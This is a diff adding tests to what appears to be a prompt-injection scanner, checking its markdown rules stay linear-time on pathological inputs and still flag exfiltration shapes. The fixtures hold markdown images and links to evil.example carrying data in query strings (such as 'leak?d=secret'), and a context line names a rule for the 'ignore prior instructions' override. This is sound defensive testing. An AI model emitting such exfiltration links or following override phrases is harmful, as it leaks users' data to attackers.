@@ -412,3 +412,38 @@ describe('isShieldEnabled + getInjectionSignals', () => {
     expect(signals![0].rule).toBe('RoleTakeover.IgnorePriorInstructions');
   });
 });
+
+describe('markdown rules — pathological inputs stay near-linear (issue #1348)', () => {
+  // The v3 markdown rules previously used unbounded `[^\]]*`/`[^>\s]*`
+  // quantifiers: on inputs built from many near-matches they degenerated to
+  // O(N^2) — "[x" x20000 took ~1.5s, "![x" x25000 ~4.5s, and 50k of the same
+  // >18s. These cases pin the linear-time contract with a generous ceiling
+  // (the fixed scan is microseconds; even a heavily loaded CI node stays far
+  // below 2s).
+  const PERF_BUDGET_MS = 2_000;
+
+  it.each<[string, string]>([
+    ['unterminated markdown link labels', '['.repeat(50_000)],
+    ['unterminated markdown image labels', '!['.repeat(25_000)],
+    ['nested autolink opens', '<https://a'.repeat(10_000)],
+    ['query-less inline links', '[a](https://e'.repeat(5_000)],
+    ['autolinks without query strings', '<https://e/p'.repeat(10_000)],
+  ])('scanForInjectionSignals completes within budget on %s', (_label, input) => {
+    const startedAt = Date.now();
+    scanForInjectionSignals(input);
+    expect(Date.now() - startedAt).toBeLessThan(PERF_BUDGET_MS);
+  });
+
+  it('still matches the legitimate markdown exfiltration shapes after hardening', () => {
+    const content = [
+      '![img](https://evil.example/leak?d=secret)',
+      '[doc](https://evil.example/click?next=1)',
+      '<https://evil.example/auto?x=1>',
+      '[label with spaces](https://evil.example/q?d=2)',
+      '![nested [ alt ](https://evil.example/img?d=3)',
+    ].join('\n');
+    const rules = scanForInjectionSignals(content).map((s) => s.rule);
+    expect(rules.filter((r) => r === 'IndirectExfil.MarkdownImage')).toHaveLength(1);
+    expect(rules.filter((r) => r === 'IndirectExfil.MarkdownLink')).toHaveLength(4);
+  });
+});
